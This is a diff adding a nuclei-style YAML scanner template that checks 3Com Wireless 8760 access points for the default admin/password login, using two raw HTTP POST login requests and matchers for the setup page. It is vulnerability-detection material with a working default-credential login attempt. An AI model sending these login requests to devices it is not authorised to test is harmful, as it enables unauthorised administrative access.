@@ -1,0 +1,50 @@
+id: 3Com-wireless-default-login
+name: 3Com Wireless 8760 Dual Radio - Default Login
+author: ritikchaddha
+severity: high
+description: 3COM Wireless 8760 Dual Radio contains a default login vulnerability. Default admin login password 'password' was found.
+tags:
+- default-login
+- 3com
+- vuln
+- nuclei
+references:
+- https://www.speedguide.net/routers/3com-wl-546-3com-wireless-8760-dual-radio-11abg-1256
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /index.htm HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    userid={{username}}&passwd={{password}}&Submit=LOGIN'
+  - 'POST /login.html HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    username={{username}}&password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - password
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - alt="Advanced Configuration"
+    - image/setup_wizard
+  - type: status
+    status:
+    - 200
